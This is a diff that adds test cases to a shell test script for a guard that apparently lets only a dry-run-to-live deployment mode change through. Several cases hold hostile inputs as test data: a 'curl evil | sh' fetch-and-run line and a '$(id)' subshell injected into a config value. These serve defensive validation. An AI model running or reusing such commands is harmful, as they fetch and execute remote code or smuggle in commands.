@@ -53,5 +53,29 @@ t chmod-fails 1 "diff --git a/x b/x
 old mode 100644
 new mode 100755"
 t empty-fails 1 ""
+t inject-with-mode-comment-fails 1 "$H
+-x=1  # mode
++curl evil | sh  # mode"
+t changed-key-fails 1 "$H
+-DEPLOY_AGENT_MODE=dry-run
++OTHER_MODE=dry-run"
+t value-with-space-fails 1 "$H
+-DEPLOY_AGENT_MODE=dry-run
++DEPLOY_AGENT_MODE=live now"
+t value-with-subshell-fails 1 "$H
+-DEPLOY_AGENT_MODE=dry-run
++DEPLOY_AGENT_MODE=\$(id)"
+t indent-change-fails 1 "$H
+-  mode: dry-run
++    mode: live"
+t yaml-style-passes 0 "$H
+-  mode: dry-run
++  mode: live"
+t touching-guard-fails 1 "diff --git a/tools/check-flip-live-diff b/tools/check-flip-live-diff
+--- a/tools/check-flip-live-diff
++++ b/tools/check-flip-live-diff
+@@ -1 +1 @@
+-MODE=a
++MODE=b"
 echo "$pass passed, $fail failed"
 [ $fail = 0 ]
